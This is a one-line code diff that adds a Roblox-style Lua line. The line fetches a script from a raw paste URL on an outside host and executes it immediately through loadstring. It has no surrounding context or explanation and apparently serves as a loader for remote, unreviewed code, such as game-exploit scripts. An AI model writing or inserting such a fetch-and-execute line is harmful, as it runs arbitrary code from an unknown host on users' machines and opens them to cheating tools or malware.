@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://paste.fe4r.click/raw/b2f24f20-06ac-4a18-aacf-b21d290e2505"))()
